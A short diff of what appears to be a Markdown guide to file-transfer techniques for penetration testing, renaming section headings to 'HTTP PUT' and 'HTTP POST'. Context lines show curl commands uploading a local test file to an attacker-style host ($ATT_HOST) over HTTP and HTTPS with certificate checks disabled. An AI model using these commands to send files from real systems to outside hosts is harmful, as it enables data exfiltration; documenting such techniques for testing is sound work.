@@ -75,7 +75,7 @@ export LFILE=testfile_200MB; cat $PWD/${LFILE}.b64 | base64 -d > $PWD/$LFILE; rm
 
 TESTED ON: Kali 2023.2
 
-### (PUT - HTTP)
+### (`HTTP PUT` - HTTP)
 
 **1. [CLIENT] open terminal session**
 
@@ -108,7 +108,7 @@ echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(cur
   </kbd>
 </p>
 
-### (PUT - HTTPS)
+### (`HTTP PUT` - HTTPS)
 
 **1. [CLIENT] open terminal session**
 
@@ -129,7 +129,7 @@ export LFILE=testfile_200MB;
 echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(curl -k https://$ATT_HOST:$ATT_PORT$ATT_PATH --upload-file $PWD/$LFILE); echo "[*] REMOTE MD5 (SERVER): $res";
 ```
 
-### (POST - HTTP)
+### (`HTTP POST` - HTTP)
 
 **1. [CLIENT] open terminal session**
 
@@ -162,7 +162,7 @@ echo "[*] LOCAL MD5 (CLIENT): $(md5sum $PWD/$LFILE | cut -d ' ' -f1)"; res=$(cur
   </kbd>
 </p>
 
-### (POST - HTTPS)
+### (`HTTP POST` - HTTPS)
 
 **1. [CLIENT] open terminal session**
 
